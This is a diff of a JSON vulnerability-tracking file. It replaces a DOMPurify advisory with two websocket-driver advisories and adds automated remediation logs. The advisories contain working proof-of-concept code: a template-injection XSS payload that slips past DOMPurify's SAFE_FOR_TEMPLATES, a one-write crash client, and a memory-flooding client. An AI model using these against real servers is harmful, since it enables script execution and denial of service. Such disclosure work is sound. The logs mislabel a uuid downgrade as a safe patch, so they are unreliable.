parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div ",
-      "details": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div ",
+      "id": "GHSA-mxfr-rg9v-vp3c",
+      "cveId": "CVE-2026-144303",
+      "title": "websocket-driver: websocket-driver: Server crash triggered by client sending message data in the same TCP chunk as request headers",
+      "summary": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to crash by a remote client sending WebSocket message data in the TCP chunk as its handshake request headers.\n\n### Details\n\nThe `websocket.http()` driver constructor is designed to be used with the Node HTTP `upgrade` event, which yields an HTTP request, the bare TCP socket, and a buffer containing the request body to the event listener. The documentation instructs users to pass the request body to the driver, before calling `start()` on it, like so:\n\n```js\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n  let driver = websocket.http(request)\n  driver.io.write(body)\n  // set up event listeners...\n  driver.start()\n})\n```\n\nThis API was originally designed to deal with the Draft 76 handshake, which included an 8-byte body as part of the handshake data. When this version is in use, the driver handles this sequence of calls correctly.\n\nWhen the RFC 6455 standard protocol is in use, `body` should typically be empty, since clients should not send messages before the handshake completes. However, if `body` is not empty, then passing it to `driver.io.write()` before calling `driver.start()` triggers an exception due to the parser not being initialised. This exception crashes the process.\n\nThis has been mitigated by buffering this input and parsing it when `start()` is called, so that any data received before `start()` is called is not lost. This buffering is subject to the `maxLength` configuration parameter so clients cannot abuse this to grow the server's buffer indefinitely.\n\n### Proof of concept\n\nGiven a server set up as follows:\n\n```js\nconst http = require('http')\nconst websocket = require('websocket-driver')\n\nlet server = http.createServer()\n\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n\n  let driver = websocket.http(request)\n\n  driver.io.write(body)\n  socket.pipe(driver.io).pipe(socket)\n\n  driver.messages.on('data', (m) => console.log({ m }))\n\n  driver.start()\n})\n\nserver.listen(5077, '127.0.0.1')\n```\n\nThe following client opens a connection and constructs a buffer containing WebSocket handshake headers immediately followed by a WebSocket message. It writes this buffer to the socket as a single chunk.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nlet httpMessage = Buffer.from(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\n// FIN = 1, mask key 00 00 00 00, payload 'a'\nlet maskedTextFrame = Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61])\n\n// the frame is sent in the same write as the handshake,\n// so it arrives in the `body` (head) argument of the 'upgrade' event\nsocket.write(Buffer.concat([httpMessage, maskedTextFrame]))\nsocket.on('error', () => {})\n```\n\nOn receiving this chunk, the server immediately crashes. After patching, the server prints the message the client sent.\n\n### Impact\n\nAn unauthenticated remote client can crash any Node.js process that follows the README's \"Server-side with HTTP\" example, with a single TCP write.",
+      "details": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to crash by a remote client sending WebSocket message data in the TCP chunk as its handshake request headers.\n\n### Details\n\nThe `websocket.http()` driver constructor is designed to be used with the Node HTTP `upgrade` event, which yields an HTTP request, the bare TCP socket, and a buffer containing the request body to the event listener. The documentation instructs users to pass the request body to the driver, before calling `start()` on it, like so:\n\n```js\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n  let driver = websocket.http(request)\n  driver.io.write(body)\n  // set up event listeners...\n  driver.start()\n})\n```\n\nThis API was originally designed to deal with the Draft 76 handshake, which included an 8-byte body as part of the handshake data. When this version is in use, the driver handles this sequence of calls correctly.\n\nWhen the RFC 6455 standard protocol is in use, `body` should typically be empty, since clients should not send messages before the handshake completes. However, if `body` is not empty, then passing it to `driver.io.write()` before calling `driver.start()` triggers an exception due to the parser not being initialised. This exception crashes the process.\n\nThis has been mitigated by buffering this input and parsing it when `start()` is called, so that any data received before `start()` is called is not lost. This buffering is subject to the `maxLength` configuration parameter so clients cannot abuse this to grow the server's buffer indefinitely.\n\n### Proof of concept\n\nGiven a server set up as follows:\n\n```js\nconst http = require('http')\nconst websocket = require('websocket-driver')\n\nlet server = http.createServer()\n\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n\n  let driver = websocket.http(request)\n\n  driver.io.write(body)\n  socket.pipe(driver.io).pipe(socket)\n\n  driver.messages.on('data', (m) => console.log({ m }))\n\n  driver.start()\n})\n\nserver.listen(5077, '127.0.0.1')\n```\n\nThe following client opens a connection and constructs a buffer containing WebSocket handshake headers immediately followed by a WebSocket message. It writes this buffer to the socket as a single chunk.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nlet httpMessage = Buffer.from(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\n// FIN = 1, mask key 00 00 00 00, payload 'a'\nlet maskedTextFrame = Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61])\n\n// the frame is sent in the same write as the handshake,\n// so it arrives in the `body` (head) argument of the 'upgrade' event\nsocket.write(Buffer.concat([httpMessage, maskedTextFrame]))\nsocket.on('error', () => {})\n```\n\nOn receiving this chunk, the server immediately crashes. After patching, the server prints the message the client sent.\n\n### Impact\n\nAn unauthenticated remote client can crash any Node.js process that follows the README's \"Server-side with HTTP\" example, with a single TCP write.",
       "ecosystem": "npm",
-      "affectedPackage": "dompurify",
-      "vulnerableRange": "< 3.5.0",
-      "safeVersion": "3.5.0",
+      "affectedPackage": "websocket-driver",
+      "vulnerableRange": "< 0.8.3",
+      "safeVersion": "0.8.3",
       "severity": "HIGH",
       "cvssScore": 8.1,
-      "publishedAt": "2026-12-03T23:56:52Z",
+      "publishedAt": "2026-12-04T21:54:48Z",
       "source": "OSV.dev",
-      "url": "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j",
+      "url": "https://github.com/faye/websocket-driver-node/security/advisories/GHSA-mxfr-rg9v-vp3c",
+      "impactedProjectIds": [
+        "elly-admin",
+        "elly-tenant"
+      ]
+    },
+    {
+      "id": "GHSA-pgmr-8h6h-x8vv",
+      "cveId": "CVE-2026-144302",
+      "title": "websocket-driver: websocket-driver: Memory exhaustion triggered by client continuing to send message data after the server sent a Close frame",
+      "summary": "### Summary\n\nA WebSocket server built using `websocket-driver` can be made to buffer data from the client beyond the limit set by `maxLength`, if it attempts to close the socket but the client ignores this request and continues to send data on a half-open socket.\n\n### Details\n\nWhen a `websocket-driver` instance calls `close()`, this has the effect of sending a WebSocket Close frame to the other peer. The peer should respond with its own Close frame and then both parties should close the connection.\n\nIf the client ignores the Close frame, and instead continues to send message data, the server will continue to process this data (as it is listening for the client's Close response). However, it does not validate messages as it normally would and fails to reject messages that exceed `maxLength`. This happens even if the server closes the TCP socket, as the client can take advantage of TCP's half-open behaviour to keep sending data.\n\nThe client can abuse this to make the server buffer an indefinite volume of data, ignoring the `maxLength` setting, until it runs out of memory and crashes.\n\nThis was caused by the driver not enforcing validating on incoming messages. It has been mitigated by making the `close()` method put the parser in a state where `maxLength` will still be enforced, and a too-large message will result in it failing the connection.\n\n### Proof of concept\n\nGiven a server configured as follows, which responds to an incoming message by invoking `driver.close()`:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nlet server = net.createServer((connection) => {\n  let driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n  driver.on('close', () => connection.end())\n\n  connection.pipe(driver.io).pipe(connection)\n\n  // the application starts the closing handshake, e.g. it rejects a message\n  driver.on('message', () => driver.close())\n})\n\nserver.listen(5077, '127.0.0.1')\n\n// observation only: external memory held by ArrayBuffers (MiB)\nsetInterval(() => {\n  let MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nA client may connect to this server, send a WebSocket handshake, followed by a simple message, triggering the server's `close()` call. After this, it ignores the server's request to close the socket and instead initiates the sending of a very large message, beyond the size limit normally allowed by the server.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  // masked text frame, FIN = 1, payload 'a' -> server replies with a Close frame\n  socket.write(Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61]))\n\n  socket.once('data', () => {\n    // ignore the Close frame\n    // masked binary frame, FIN = 1, 64-bit payload length = 2^53 - 1\n    socket.write(Buffer.from([0x82, 0xff, 0x00, 0x1f, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0, 0, 0, 0]))\n\n    let chunk = Buffer.alloc(1 << 20)\n    let flood = () => {\n      while (socket.write(chunk)) {}\n      socket.once('drain', flood)\n    }\n    flood()\n  })\n})\n\nsocket.on('error', () => {})\n```\n\nWhen this client connects, the server's memory use will grow indefinitely. After patching, the server rejects the large message and its memory use remains stable.\n\n### Impact\n\nAfter a server calls `driver.close()`, an unauthenticated client that ignores the Close frame can make the server buffer unlimited data until it runs out of memory.",
+      "details": "### Summary\n\nA WebSocket server built using `websocket-driver` can be made to buffer data from the client beyond the limit set by `maxLength`, if it attempts to close the socket but the client ignores this request and continues to send data on a half-open socket.\n\n### Details\n\nWhen a `websocket-driver` instance calls `close()`, this has the effect of sending a WebSocket Close frame to the other peer. The peer should respond with its own Close frame and then both parties should close the connection.\n\nIf the client ignores the Close frame, and instead continues to send message data, the server will continue to process this data (as it is listening for the client's Close response). However, it does not validate messages as it normally would and fails to reject messages that exceed `maxLength`. This happens even if the server closes the TCP socket, as the client can take advantage of TCP's half-open behaviour to keep sending data.\n\nThe client can abuse this to make the server buffer an indefinite volume of data, ignoring the `maxLength` setting, until it runs out of memory and crashes.\n\nThis was caused by the driver not enforcing validating on incoming messages. It has been mitigated by making the `close()` method put the parser in a state where `maxLength` will still be enforced, and a too-large message will result in it failing the connection.\n\n### Proof of concept\n\nGiven a server configured as follows, which responds to an incoming message by invoking `driver.close()`:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nlet server = net.createServer((connection) => {\n  let driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n  driver.on('close', () => connection.end())\n\n  connection.pipe(driver.io).pipe(connection)\n\n  // the application starts the closing handshake, e.g. it rejects a message\n  driver.on('message', () => driver.close())\n})\n\nserver.listen(5077, '127.0.0.1')\n\n// observation only: external memory held by ArrayBuffers (MiB)\nsetInterval(() => {\n  let MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nA client may connect to this server, send a WebSocket handshake, followed by a simple message, triggering the server's `close()` call. After this, it ignores the server's request to close the socket and instead initiates the sending of a very large message, beyond the size limit normally allowed by the server.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  // masked text frame, FIN = 1, payload 'a' -> server replies with a Close frame\n  socket.write(Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61]))\n\n  socket.once('data', () => {\n    // ignore the Close frame\n    // masked binary frame, FIN = 1, 64-bit payload length = 2^53 - 1\n    socket.write(Buffer.from([0x82, 0xff, 0x00, 0x1f, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0, 0, 0, 0]))\n\n    let chunk = Buffer.alloc(1 << 20)\n    let flood = () => {\n      while (socket.write(chunk)) {}\n      socket.once('drain', flood)\n    }\n    flood()\n  })\n})\n\nsocket.on('error', () => {})\n```\n\nWhen this client connects, the server's memory use will grow indefinitely. After patching, the server rejects the large message and its memory use remains stable.\n\n### Impact\n\nAfter a server calls `driver.close()`, an unauthenticated client that ignores the Close frame can make the server buffer unlimited data until it runs out of memory.",
+      "ecosystem": "npm",
+      "affectedPackage": "websocket-driver",
+      "vulnerableRange": "< 0.8.3",
+      "safeVersion": "0.8.3",
+      "severity": "HIGH",
+      "cvssScore": 8.1,
+      "publishedAt": "2026-12-04T21:54:20Z",
+      "source": "OSV.dev",
+      "url": "https://github.com/faye/websocket-driver-node/security/advisories/GHSA-pgmr-8h6h-x8vv",
       "impactedProjectIds": [
         "elly-admin",
         "elly-tenant"
@@ -2542,6 +2562,148 @@
     }
   ],
   "remediationHistory": [
+    {
+      "id": "cron-rem-1796512966407-4nxz",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-05T23:22:46.407Z",
+      "packageName": "websocket-driver",
+      "fromVersion": "0.8.2",
+      "toSafeVersion": "0.8.3",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-144303",
+        "CVE-2026-144302"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified websocket-driver from 0.8.2 to 0.8.3",
+      "canaryBranch": "security/batch-canary-elly-tenant",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-tenant' dalında toplandı (0.8.2 -> 0.8.3, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'websocket-driver@0.8.3' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run format:check' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'websocket-driver@0.8.3' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-tenant' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada websocket-driver@0.8.2 için CVE-2026-144303, CVE-2026-144302 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-tenant) içinde package.json üzerinde websocket-driver -> 0.8.3 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (0.8.2 → 0.8.3): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: websocket-driver@0.8.3 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-peer-1796512964921-baof",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-05T23:22:44.921Z",
+      "packageName": "uuid",
+      "fromVersion": "14.0.2",
+      "toSafeVersion": "14.0.0",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "PEER-SYNC"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "logs": [
+        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
+        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
+        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
+      ]
+    },
+    {
+      "id": "cron-rem-1796512959998-eivo",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-05T23:22:39.998Z",
+      "packageName": "websocket-driver",
+      "fromVersion": "0.8.2",
+      "toSafeVersion": "0.8.3",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "CVE-2026-144303",
+        "CVE-2026-144302"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified websocket-driver from 0.8.2 to 0.8.3",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-admin' dalında toplandı (0.8.2 -> 0.8.3, SAFE_PATCH)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (SAFE_PATCH) uyumluluğu doğrulandı; 'websocket-driver@0.8.3' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run test:ci' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'websocket-driver@0.8.3' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-admin' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada websocket-driver@0.8.2 için CVE-2026-144303, CVE-2026-144302 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-admin) içinde package.json üzerinde websocket-driver -> 0.8.3 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run test:ci (SAFE_PATCH: Güvenli Patch Güncellemesi (0.8.2 → 0.8.3): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/elly-admin-panel' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: websocket-driver@0.8.3 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
     {
       "id": "cron-rem-1796408591615-au00",
       "projectId": "elly-tenant",
@@ -2598,30 +2760,6 @@
         "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (MINOR_VERIFY: Minor Sürüm Güncellemesi (3.4.18 → 3.5.0): Geriye dönük uyumlu (SemVer), Type-Check & Build doğrulaması sonrası güvenle uygulanır.) -> PASSED (EXIT 0)",
         "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
         "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: dompurify@3.5.0 üzerinde kalan zafiyet = 0 (TEMİZ)"
-      ]
-    },
-    {
-      "id": "cron-peer-1796408588972-mcbi",
-      "projectId": "elly-admin",
-      "projectName": "elly-admin",
-      "timestamp": "2026-12-04T18:23:08.972Z",
-      "packageName": "uuid",
-      "fromVersion": "14.0.2",
-      "toSafeVersion": "14.0.0",
-      "upgradeRisk": "SAFE_PATCH",
-      "cveIds": [
-        "PEER-SYNC"
-      ],
-      "verifyStatus": "PASSED",
-      "deployStatus": "AUTO_MERGED_DEPLOYED",
-      "deployTarget": "Vercel",
-      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
-      "canaryBranch": "security/batch-canary-elly-admin",
-      "autoMergedToMain": true,
-      "logs": [
